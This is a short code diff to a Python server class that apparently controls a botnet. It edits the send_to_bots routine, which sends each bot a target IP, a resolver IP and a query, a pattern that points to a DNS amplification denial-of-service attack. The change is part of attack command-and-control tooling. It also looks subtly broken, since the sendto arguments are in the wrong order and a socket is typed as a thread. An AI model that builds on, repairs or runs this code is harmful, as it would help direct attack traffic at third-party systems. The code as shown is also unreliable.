@@ -13,6 +13,7 @@ class Server:
     bot_port: int
     botnets: list
     botnet_thread: threading.Thread
+    botnet_socket: threading.Thread = None
     
     def __init__(self, host: str, hack_port: int, bot_port: int) -> None:
         self.host = host
@@ -71,7 +72,5 @@ class Server:
     def send_to_bots(self):
         s = self.botnet_socket
         for adr in self.botnets:
-            s.connect(adr)
-
-            s.send(f"{self.target_IP}\n{self.resolver_IP}\n{self.query}\n".encode())
+            s.sendto(adr, f"{self.target_IP}\n{self.resolver_IP}\n{self.query}\n".encode())
 
